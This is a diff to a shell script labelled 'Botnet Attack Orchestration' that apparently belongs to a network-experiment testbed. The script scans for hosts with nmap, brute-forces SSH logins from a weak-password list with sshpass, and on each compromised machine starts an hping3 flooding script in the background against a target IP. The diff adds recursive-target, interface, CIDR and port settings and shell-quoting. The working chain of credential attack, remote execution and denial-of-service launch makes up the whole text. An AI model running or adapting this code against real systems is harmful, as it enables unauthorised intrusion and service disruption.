@@ -15,6 +15,10 @@ PASSWORD_LIST="${PASSWORD_LIST:-/app/ssh_weak_passwords.txt}"
 ATTACK_TARGET_IP="${ATTACK_TARGET_IP:-}"
 ATTACK_START="${ATTACK_START:-60}"
 ATTACK_STOP="${ATTACK_STOP:-120}"
+ATTACK_RECURSIVE="${ATTACK_RECURSIVE:-0}"
+ATTACK_ALLOWED_INTERFACES="${ATTACK_ALLOWED_INTERFACES:-${MENTORED_EXP_IFNAME:-net1}}"
+ATTACK_ALLOWED_CIDRS="${ATTACK_ALLOWED_CIDRS:-$TARGET_NETWORK}"
+ATTACK_PORT="${ATTACK_PORT:-80}"
 
 echo "[*] ============================================"
 echo "[*] Botnet Attack Orchestration"
@@ -23,6 +27,9 @@ echo "[*] SSH User: $SSH_USER"
 echo "[*] Password List: $PASSWORD_LIST"
 echo "[*] Attack Target IP: $ATTACK_TARGET_IP"
 echo "[*] Attack Window: T+${ATTACK_START}s to T+${ATTACK_STOP}s"
+echo "[*] Recursive Targets: $ATTACK_RECURSIVE"
+echo "[*] Allowed Interfaces: $ATTACK_ALLOWED_INTERFACES"
+echo "[*] Allowed CIDRs: $ATTACK_ALLOWED_CIDRS"
 echo "[*] ============================================"
 
 # Phase 1: Discover live hosts with nmap
@@ -108,7 +115,13 @@ for target in "${COMPROMISED_IPS[@]}"; do
   # Chain: timeout -> sshpass -> ssh. Also add SSH ConnectTimeout.
   timeout 30 sshpass -p "$PASSWORD" ssh -T -o StrictHostKeyChecking=no -o ConnectTimeout=10 "$SSH_USER@$target" <<EOF
 chmod +x /tmp/hping3_attack.sh
-nohup bash /tmp/hping3_attack.sh $ATTACK_TARGET_IP $ATTACK_START $ATTACK_STOP </dev/null >/tmp/hping3.log 2>&1 &
+nohup env ATTACK_RECURSIVE=$(printf '%q' "$ATTACK_RECURSIVE") \
+  ATTACK_ALLOWED_INTERFACES=$(printf '%q' "$ATTACK_ALLOWED_INTERFACES") \
+  ATTACK_ALLOWED_CIDRS=$(printf '%q' "$ATTACK_ALLOWED_CIDRS") \
+  ATTACK_PORT=$(printf '%q' "$ATTACK_PORT") \
+  bash /tmp/hping3_attack.sh $(printf '%q' "$ATTACK_TARGET_IP") \
+  $(printf '%q' "$ATTACK_START") $(printf '%q' "$ATTACK_STOP") \
+  </dev/null >/tmp/hping3.log 2>&1 &
 disown
 EOF
   RC=$?
